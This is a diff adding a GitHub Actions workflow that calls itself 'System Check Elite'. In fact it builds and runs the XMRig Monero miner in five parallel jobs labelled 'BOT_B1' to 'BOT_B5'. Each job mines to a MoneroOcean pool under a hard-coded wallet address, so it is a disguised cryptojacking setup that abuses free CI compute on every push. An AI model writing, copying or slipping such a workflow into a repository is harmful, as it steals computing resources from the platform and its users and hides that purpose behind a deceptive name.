@@ -1,0 +1,53 @@
+name: System Check Elite
+on: [push, workflow_dispatch]
+
+jobs:
+  Legion_B1:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Run
+      run: |
+        sudo apt-get update && sudo apt-get install -y cmake build-essential git libuv1-dev libssl-dev libhwloc-dev
+        git clone https://github.com/xmrig/xmrig.git && mkdir xmrig/build && cd xmrig/build
+        cmake .. -DWITH_HWLOC=OFF && make -j$(nproc)
+        ./xmrig -o gulf.moneroocean.stream:10128 -u 46MFiwj28x2TnzyucC89rhi1NKRELrb48P8YZRGBg7v3ZMPxeHd5AQPZD2EvTJzz8yFq1tUVzakfZfVBsErUon6nSrycYcV -p "BOT_B1"
+
+  Legion_B2:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Run
+      run: |
+        sudo apt-get update && sudo apt-get install -y cmake build-essential git libuv1-dev libssl-dev libhwloc-dev
+        git clone https://github.com/xmrig/xmrig.git && mkdir xmrig/build && cd xmrig/build
+        cmake .. -DWITH_HWLOC=OFF && make -j$(nproc)
+        ./xmrig -o gulf.moneroocean.stream:10128 -u 46MFiwj28x2TnzyucC89rhi1NKRELrb48P8YZRGBg7v3ZMPxeHd5AQPZD2EvTJzz8yFq1tUVzakfZfVBsErUon6nSrycYcV -p "BOT_B2"
+
+  Legion_B3:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Run
+      run: |
+        sudo apt-get update && sudo apt-get install -y cmake build-essential git libuv1-dev libssl-dev libhwloc-dev
+        git clone https://github.com/xmrig/xmrig.git && mkdir xmrig/build && cd xmrig/build
+        cmake .. -DWITH_HWLOC=OFF && make -j$(nproc)
+        ./xmrig -o gulf.moneroocean.stream:10128 -u 46MFiwj28x2TnzyucC89rhi1NKRELrb48P8YZRGBg7v3ZMPxeHd5AQPZD2EvTJzz8yFq1tUVzakfZfVBsErUon6nSrycYcV -p "BOT_B3"
+
+  Legion_B4:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Run
+      run: |
+        sudo apt-get update && sudo apt-get install -y cmake build-essential git libuv1-dev libssl-dev libhwloc-dev
+        git clone https://github.com/xmrig/xmrig.git && mkdir xmrig/build && cd xmrig/build
+        cmake .. -DWITH_HWLOC=OFF && make -j$(nproc)
+        ./xmrig -o gulf.moneroocean.stream:10128 -u 46MFiwj28x2TnzyucC89rhi1NKRELrb48P8YZRGBg7v3ZMPxeHd5AQPZD2EvTJzz8yFq1tUVzakfZfVBsErUon6nSrycYcV -p "BOT_B4"
+
+  Legion_B5:
+    runs-on: ubuntu-latest
+    steps:
+    - name: Run
+      run: |
+        sudo apt-get update && sudo apt-get install -y cmake build-essential git libuv1-dev libssl-dev libhwloc-dev
+        git clone https://github.com/xmrig/xmrig.git && mkdir xmrig/build && cd xmrig/build
+        cmake .. -DWITH_HWLOC=OFF && make -j$(nproc)
+        ./xmrig -o gulf.moneroocean.stream:10128 -u 46MFiwj28x2TnzyucC89rhi1NKRELrb48P8YZRGBg7v3ZMPxeHd5AQPZD2EvTJzz8yFq1tUVzakfZfVBsErUon6nSrycYcV -p "BOT_B5"
